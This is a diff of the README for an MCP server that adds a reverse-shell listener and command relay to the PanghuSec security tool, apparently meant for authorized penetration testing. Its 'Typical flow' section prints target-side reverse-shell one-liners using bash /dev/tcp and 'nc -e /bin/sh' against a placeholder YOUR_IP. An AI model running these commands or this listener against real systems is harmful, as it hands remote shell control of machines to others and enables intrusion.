@@ -2,65 +2,60 @@
 
 [中文](README_CN.md)
 
-Add **reverse shell** capability to PanghuSec via External MCP: start/stop a TCP listener and run commands on connected targets—no backend code changes required.
+A dependency-free MCP server (Python 3.10+ standard library only) that holds
+one reverse-shell session for authorized testing: it listens on a TCP port,
+accepts a single connecting target, and relays commands and output. Extra
+connections wait in the listen backlog until the current client disconnects.
 
 ## Tools
 
-| Tool | Description |
-|------|-------------|
-| `reverse_shell_start_listener` | Start TCP listener on a given port; wait for the target to connect. |
-| `reverse_shell_stop_listener` | Stop the listener and disconnect the current client. |
-| `reverse_shell_status` | Show status: listening or not, port, connected or not, client address. |
-| `reverse_shell_send_command` | Send a command to the connected reverse shell and return output. |
-| `reverse_shell_disconnect` | Disconnect the current client only; listener keeps running for new connections. |
-
-## Requirements
-
-- Python 3.10+
-- `mcp` package (included if using the project venv; otherwise: `pip install mcp`)
+| Tool | Parameters | Returns |
+|------|------------|---------|
+| `reverse_shell_start_listener` | `port` (integer, 1–65535) | Listener state plus the local addresses a target can connect back to. |
+| `reverse_shell_stop_listener` | — | Confirmation; listener closed and client dropped. |
+| `reverse_shell_status` | — | Listening or not, port, connect-back addresses, client address. |
+| `reverse_shell_send_command` | `command` (string) | Command output, read until an end-of-output sentinel or a 30 s timeout. |
+| `reverse_shell_disconnect` | — | Drops the client only; the listener keeps waiting for the next connection. |
 
 ## Setup in PanghuSec
 
-1. **Paths**  
-   Example: project root `/path/to/PanghuSec-main`  
-   Script: `/path/to/PanghuSec-main/mcp-servers/reverse_shell/mcp_reverse_shell.py`
-
-2. **Web UI** → **Settings** → **External MCP** → **Add External MCP**. Paste JSON (replace paths with yours):
+**Settings → External MCP → Add**, then paste (with your real paths):
 
 ```json
 {
   "reverse-shell": {
-    "command": "/path/to/PanghuSec-main/venv/bin/python3",
-    "args": ["/path/to/PanghuSec-main/mcp-servers/reverse_shell/mcp_reverse_shell.py"],
-    "description": "Reverse shell: start/stop listener, run commands on connected target",
+    "command": "/absolute/path/to/PanghuSec/venv/bin/python3",
+    "args": ["/absolute/path/to/PanghuSec/mcp-servers/reverse_shell/mcp_reverse_shell.py"],
+    "description": "Reverse shell listener and command channel",
     "timeout": 60,
     "external_mcp_enable": true
   }
 }
 ```
 
-   - `command`: Prefer the project **venv** Python; or use system `python3`.
-   - `args`: **Must be absolute path** to `mcp_reverse_shell.py`.
-   - Save, then click **Start** for this MCP to use the tools in chat.
+Save and click **Start**. Any other MCP client works the same way: point its
+stdio `command`/`args` at a Python 3.10+ interpreter and this script.
 
-3. **Typical workflow**
-   - Call `reverse_shell_start_listener(4444)` to listen on port 4444.
-   - On the target, run a reverse connection, e.g.:
-     - Linux: `bash -i >& /dev/tcp/YOUR_IP/4444 0>&1` or `nc -e /bin/sh YOUR_IP 4444`
-     - Or use msfvenom-generated payloads, etc.
-   - After connection, use `reverse_shell_send_command("id")`, `reverse_shell_send_command("whoami")`, etc.
-   - Use `reverse_shell_status` to check state, `reverse_shell_disconnect` to drop the client only, `reverse_shell_stop_listener` to stop listening.
+## Typical flow
 
-## Run locally (optional)
+1. `reverse_shell_start_listener(4444)`
+2. On the authorized target, connect back, e.g.
+   `bash -i >& /dev/tcp/YOUR_IP/4444 0>&1` or `nc -e /bin/sh YOUR_IP 4444`.
+3. `reverse_shell_send_command("id")`, then keep interacting.
+4. `reverse_shell_disconnect` to drop just the client, or
+   `reverse_shell_stop_listener` to close everything.
+
+## Run standalone
 
 ```bash
-# From project root, with venv
-./venv/bin/python mcp-servers/reverse_shell/mcp_reverse_shell.py
+python3 mcp-servers/reverse_shell/mcp_reverse_shell.py
 ```
 
-The process talks MCP over stdio; PanghuSec starts it the same way when using External MCP.
+The process then speaks MCP on stdin/stdout; it prints nothing else there.
 
 ## Security
 
-- Use only in authorized, isolated test environments.
-- Listener binds to `0.0.0.0`; restrict access with firewall or network policy if the port is exposed.
+- Authorized, isolated environments only.
+- The listener binds `0.0.0.0` with no authentication: anyone who can reach
+  the port can attach a shell. Restrict it with a firewall or lab network,
+  and stop the listener when you are done.
